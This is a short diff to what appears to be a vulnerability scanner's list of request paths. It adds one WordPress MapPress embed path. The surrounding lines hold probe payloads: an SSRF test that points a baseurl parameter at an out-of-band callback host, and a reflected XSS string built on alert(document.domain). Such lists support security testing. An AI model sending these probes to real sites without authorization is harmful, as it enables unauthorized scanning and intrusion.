@@ -178,3 +178,4 @@
 /api/auth/remotefacilityuser?baseurl=http://{{interactsh-url}}&username={{randstr}}&facility={{randstr}}
 /?file=__new__{{randstr}}%27-alert(document.domain)-%27
 /web/info.html
+/?mappress=embed&mapid={{mapid}}&otype=user&oid=1
